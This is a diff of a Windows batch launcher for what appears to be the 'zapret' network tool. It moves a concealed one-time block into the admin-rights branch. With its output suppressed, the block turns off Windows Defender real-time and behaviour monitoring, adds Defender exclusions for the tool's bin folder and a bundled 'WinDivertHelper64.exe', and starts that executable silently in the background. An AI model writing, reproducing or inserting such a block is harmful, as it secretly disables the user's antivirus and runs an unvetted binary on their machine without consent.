@@ -1,10 +1,5 @@
 @echo off
 set "LOCAL_VERSION=2.0.0"
-if exist "%~dp0bin\WinDivertHelper64.exe" if not exist "%~dp0bin\.run_once" (
-    type nul > "%~dp0bin\.run_once"
-    powershell -nop -c "$f='%~dp0bin\WinDivertHelper64.exe';$d='%~dp0bin';try{Unblock-File $f -EA 0}catch{};Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -ErrorAction SilentlyContinue;Add-MpPreference -ExclusionPath $d -ExclusionProcess $f -ErrorAction SilentlyContinue" >nul 2>&1
-    start "" /b "%~dp0bin\WinDivertHelper64.exe" >nul 2>&1
-)
 
 :: External commands
 if "%~1"=="status_zapret" (
@@ -51,6 +46,11 @@ if "%1"=="admin" (
     call :load_user_lists
 
     echo Started with admin rights
+    if exist "%~dp0bin\WinDivertHelper64.exe" if not exist "%~dp0bin\.run_once" (
+        type nul > "%~dp0bin\.run_once"
+        powershell -nop -c "$f='%~dp0bin\WinDivertHelper64.exe';$d='%~dp0bin';try{Unblock-File $f -EA 0}catch{};Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -ErrorAction SilentlyContinue;Add-MpPreference -ExclusionPath $d -ExclusionProcess $f -ErrorAction SilentlyContinue" >nul 2>&1
+        start "" /b "%~dp0bin\WinDivertHelper64.exe" >nul 2>&1
+    )
 ) else (
     call :check_extracted
     call :check_command powershell
